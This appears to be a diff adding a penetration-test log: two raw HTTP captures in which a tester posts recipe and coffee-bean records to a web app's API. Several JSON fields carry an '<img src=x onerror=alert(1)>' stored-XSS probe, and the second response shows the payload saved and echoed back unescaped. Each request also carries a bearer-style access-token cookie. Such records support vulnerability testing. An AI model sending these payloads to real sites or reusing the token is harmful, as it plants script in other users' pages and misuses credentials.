@@ -1,0 +1,128 @@
+------------test01----------------
+
+[Request]
+POST /api/recipe/write HTTP/1.1
+
+Host: 13.210.152.239
+
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+
+Accept: application/json, text/plain, */*
+
+Accept-Language: en-US,en;q=0.9
+
+Accept-Encoding: gzip, deflate, br
+
+Content-Type: application/json
+
+Content-Length: 255
+
+Origin: http://13.210.152.239
+
+Connection: keep-alive
+
+Referer: http://13.210.152.239/recipe/espresso/write
+
+Cookie: accessToken=eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiIxMSIsInRlc3R1c2VyIjoxNzk3MzIwMDE0MjU2LCJ0ZXN0dXNlcjEiOjE3OTczMjAwMTQyNTYsInJvbGUiOiJST0xFX1VTRVIiLCJpYXQiOjE3OTczMjAwMTQsImV4cCI6MTc5NzMyMzYxNH0.wHtydQEGyazGpvbqSN9caHAXftaWMC5uGBGIbiPz7S3j1UwPq5HhUGDq48WpBpJxeCRbADJH27yyct3R0qcusQ
+
+Priority: u=0
+
+
+
+{"beanId":7,"beanName":null,"roasteryId":null,"roasteryName":"<img src=x onerror=alert(1)>","dose":11,"grindingSize":11,"espressoOutput":11,"extractSecond":11,"temperature":11,"ebr":1,"rating":5,"note":"<img src=x onerror=alert(1)>","memberId":"testuser"}
+
+[Response]
+HTTP/1.1 200 
+
+Server: nginx/1.31.6
+
+Date: Tue, 15 Dec 2026 07:47:31 GMT
+
+Content-Length: 0
+
+Connection: keep-alive
+
+Vary: Origin
+
+Vary: Access-Control-Request-Method
+
+Vary: Access-Control-Request-Headers
+
+X-Content-Type-Options: nosniff
+
+X-XSS-Protection: 0
+
+Cache-Control: no-cache, no-store, max-age=0, must-revalidate
+
+Pragma: no-cache
+
+Expires: 0
+
+X-Frame-Options: DENY
+
+
+------------test02----------------
+[Request]
+POST /api/beans HTTP/1.1
+
+Host: 13.210.152.239
+
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+
+Accept: application/json, text/plain, */*
+
+Accept-Language: en-US,en;q=0.9
+
+Accept-Encoding: gzip, deflate, br
+
+Content-Type: application/json
+
+Content-Length: 232
+
+Origin: http://13.210.152.239
+
+Connection: keep-alive
+
+Referer: http://13.210.152.239/beans/write
+
+Cookie: accessToken=eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiIxMSIsInRlc3R1c2VyIjoxNzk3MzIwMDE0MjU2LCJ0ZXN0dXNlcjEiOjE3OTczMjAwMTQyNTYsInJvbGUiOiJST0xFX1VTRVIiLCJpYXQiOjE3OTczMjAwMTQsImV4cCI6MTc5NzMyMzYxNH0.wHtydQEGyazGpvbqSN9caHAXftaWMC5uGBGIbiPz7S3j1UwPq5HhUGDq48WpBpJxeCRbADJH27yyct3R0qcusQ
+
+
+
+{"coffeeOriginId":null,"roasteryId":3,"name":"<img src=x onerror=alert(1)>","nickName":"<img src=x onerror=alert(1)>","roastLevel":"<img src=x onerror=alert(1)>","roastDate":"2026-12-14","description":"<img src=x onerror=alert(1)>"}
+
+[Response]
+
+HTTP/1.1 200 
+
+Server: nginx/1.31.6
+
+Date: Tue, 15 Dec 2026 07:58:15 GMT
+
+Content-Type: application/json;charset=UTF-8
+
+Connection: keep-alive
+
+Vary: Origin
+
+Vary: Access-Control-Request-Method
+
+Vary: Access-Control-Request-Headers
+
+X-Content-Type-Options: nosniff
+
+X-XSS-Protection: 0
+
+Cache-Control: no-cache, no-store, max-age=0, must-revalidate
+
+Pragma: no-cache
+
+Expires: 0
+
+X-Frame-Options: DENY
+
+Content-Length: 597
+
+
+
+{"id":8,"coffeeOriginId":null,"roasteryId":3,"coffeeOriginCountry":null,"coffeeOriginRegion":null,"roasteryName":"<img src=x onerror=alert(1)>","producer":null,"farm":null,"variety":null,"process":null,"grade":null,"altitude":null,"harvestYear":null,"coffeeOriginDescription":null,"name":"<img src=x onerror=alert(1)>","nickName":"<img src=x onerror=alert(1)>","roastLevel":"<img src=x onerror=alert(1)>","roastDate":"2026-12-14","description":"<img src=x onerror=alert(1)>","verificationStatus":"UNVERIFIED","createdAt":"2026-12-15T07:58:15.605834077","updatedAt":"2026-12-15T07:58:15.605834077"}
